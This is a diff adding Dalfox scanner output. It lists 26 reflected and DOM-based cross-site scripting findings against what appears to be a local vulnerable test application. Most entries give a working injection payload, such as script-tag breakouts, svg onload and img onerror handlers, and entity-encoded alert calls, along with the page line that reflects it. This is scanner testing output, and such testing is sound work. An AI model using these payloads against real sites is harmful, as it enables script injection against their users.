@@ -1,0 +1,238 @@
+Dalfox
+==================================================
+
+ #1
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #2
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #3
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #4
+: V
+URL: http://127.0.0.1:7000/xss/reflect/basic?in=%3C%2Fscript%3E%3Csvg%3E%3Cscript%2Fclass%3Ddalfox%3Ealert%281%29%3C%2Fscript%3E-%2526apos%3B
+: in
+Payload: </script><svg><script/class=dalfox>alert(1)</script>-%26apos;
+: High
+: 1 line:  </script><svg><script/class=dalfox>alert(1)</script>-%26apos;
+--------------------------------------------------
+
+ #5
+: R
+URL: http://127.0.0.1:7000/xss/reflect/basic_in_tag?in=%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez
+: in
+Payload: "><d3"<"/onclick=">[confirm``]"<">z
+: Medium
+: 2 line:  <B>"><d3"<"/onclick=">[confirm``]"<">z</B>
+--------------------------------------------------
+
+ #6
+: V
+URL: http://127.0.0.1:7000/xss/reflect/basic_in_tag?in=%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+: in
+Payload: '"><img/src/onerror=.1|alert`` class=dalfox>
+: High
+: 2 line:  <B>'"><img/src/onerror=.1|alert`` class=dalfox></B>
+--------------------------------------------------
+
+ #7
+: V
+URL: http://127.0.0.1:7000/xss/reflect/doubq1?in=%2527%253E%253C%2573%2556%2567%252F%256F%256E%256C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%2520%2569%2564%253D%2564%2561%256C%2566%256F%2578%253E
+: in
+Payload: '><sVg/onload=alert(1) id=dalfox>
+: High
+: 6 line:   &quot;in&quot; is: '><sVg/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #8
+: R
+URL: http://127.0.0.1:7000/xss/reflect/enc2?in=%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 6 line:  var f = "'>asd";
+--------------------------------------------------
+
+ #9
+: R
+URL: http://127.0.0.1:7000/xss/reflect/enc2?in=%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  var f = "\">asd";
+--------------------------------------------------
+
+ #10
+: V
+URL: http://127.0.0.1:7000/xss/reflect/full1?in=%27%3E%3Csvg%2Fclass%3D%27dalfox%27onLoad%3Dalert%281%29%3E
+: in
+Payload: '><svg/class='dalfox'onLoad=alert(1)>
+: High
+: 6 line:   &quot;in&quot; is: '><svg/class='dalfox'onLoad=alert(1)>
+--------------------------------------------------
+
+ #11
+: R
+URL: http://127.0.0.1:7000/xss/reflect/js4_dq?in=%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 9 line:          bad: "">asd",
+--------------------------------------------------
+
+ #12
+: R
+URL: http://127.0.0.1:7000/xss/reflect/js6_sq_combo1?in=%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  Search input" value=">asd" onBlur="blurSearchHelp()" onfocus="focusSearchHelp();
+--------------------------------------------------
+
+ #13
+: R
+URL: http://127.0.0.1:7000/xss/reflect/js6_sq_combo1?in=%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 6 line:  earch input" value="'>asd" onBlur="blurSearchHelp()" onfocus="focusSearchHelp();
+    10 line:  search&question_box='>asd', A_pt:'en_US', intl:'en_US'};
+--------------------------------------------------
+
+ #14
+: R
+URL: http://127.0.0.1:7000/xss/reflect/js_script_close?in=%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 14 line:          good: '>asd',
+--------------------------------------------------
+
+ #15
+: V
+URL: http://127.0.0.1:7000/xss/reflect/js_script_close?in=%3C%2Fscript%3E%3Csvg%3E%3Cscript%2Fclass%3Ddalfox%3Ealert%281%29%3C%2Fscript%3E-%2526apos%3B
+: in
+Payload: </script><svg><script/class=dalfox>alert(1)</script>-%26apos;
+: High
+: 14 line:          good: '</script><svg><script/class=dalfox>alert(1)</script>-%26apos;',
+--------------------------------------------------
+
+ #16
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #17
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #18
+: V
+URL: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #19
+: R
+URL: http://127.0.0.1:7000/xss/reflect/enc2?in=enc2%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 6 line:  var f = "enc2'>asd";
+--------------------------------------------------
+
+ #20
+: R
+URL: http://127.0.0.1:7000/xss/reflect/enc2?in=enc2%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  var f = "enc2\">asd";
+--------------------------------------------------
+
+ #21
+: V
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
+ #22
+: V
+URL: http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%2527%253E%253C%2573%2556%2567%252F%256F%256E%256C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%2520%2569%2564%253D%2564%2561%256C%2566%256F%2578%253E
+: in
+Payload: '><sVg/onload=alert(1) id=dalfox>
+: High
+: 6 line:  quot; is: change_me2'><sVg/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #23
+: R
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 7 line:  put value="changeme4'>asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #24
+: R
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: Medium
+: 7 line:  put value="changeme4'"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f"
+--------------------------------------------------
+
+ #25
+: V
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+--------------------------------------------------
+
+ #26
+: V
+URL: http://127.0.0.1:7000/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
